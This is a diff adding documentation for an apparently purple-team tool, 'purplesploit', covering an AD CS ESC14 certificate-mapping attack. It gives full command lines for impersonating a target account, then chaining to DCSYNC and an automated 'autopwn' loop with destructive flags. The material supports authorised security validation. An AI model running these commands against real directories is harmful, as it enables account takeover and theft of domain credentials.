@@ -1,0 +1,59 @@
+# ESC14 explicit certificate mapping through `purplesploit validate`
+
+The operator selects the CA, a client authentication template, a writable
+target account, and a host that can verify the target ticket. The command
+enrolls a certificate, temporarily adds a strong SKI mapping, authenticates as
+the target, and verifies removal of the mapping before yielding a credential.
+The target's `altSecurityIdentities` attribute must be empty at baseline.
+
+```sh
+purplesploit validate run ADCS-ESC14 \
+  --domain example.test --dc-ip 198.51.100.10 \
+  --user operator --password '<private>' \
+  --target 198.51.100.20 \
+  --param 'ca=Example-CA' \
+  --param 'template=Machine' \
+  --param 'target_account=pivot' \
+  --param 'reauth_target=198.51.100.10' \
+  --output ./validation-run --yes
+```
+
+The credential store contains the target's ticket privately. Inspect its
+public metadata and rescan or run the next discovered technique as that
+identity using the ordinary CLI. For example:
+
+```sh
+purplesploit validate creds list --output ./validation-run
+purplesploit validate discover \
+  --domain example.test --dc-ip 198.51.100.10 \
+  --as-cred pivot@example.test --target 198.51.100.10 \
+  --output ./validation-run
+purplesploit validate run DCSYNC \
+  --domain example.test --dc-ip 198.51.100.10 \
+  --as-cred pivot@example.test --target 198.51.100.10 \
+  --output ./validation-run --yes
+```
+
+For a gated automatic scan → execute → rescan loop, give the same selectors to
+`autopwn` and fence every destination. The engine can consume the ESC14 ticket
+and continue under the target identity when discovery finds a compatible next
+technique.
+
+```sh
+purplesploit validate autopwn \
+  --domain example.test --dc-ip 198.51.100.10 \
+  --user operator --password '<private>' \
+  --scope '198.51.100.10,198.51.100.20' \
+  --param 'ADCS-ESC14.ca=Example-CA' \
+  --param 'ADCS-ESC14.template=Machine' \
+  --param 'ADCS-ESC14.target_account=pivot' \
+  --param 'ADCS-ESC14.reauth_target=198.51.100.10' \
+  --output ./validation-run \
+  --execute --dangerous --yes --allow-destructive
+```
+
+The first command is the established live operator path. The automatic ESC14
+handoff has a regression test with the real executors and an injected command
+runner. The executor covers ESC14 Scenario A with an empty mapping baseline;
+other ESC14 scenarios remain open. Never reuse the temporary issued PFX or
+ticket files: the command destroys them after collecting the private ticket.
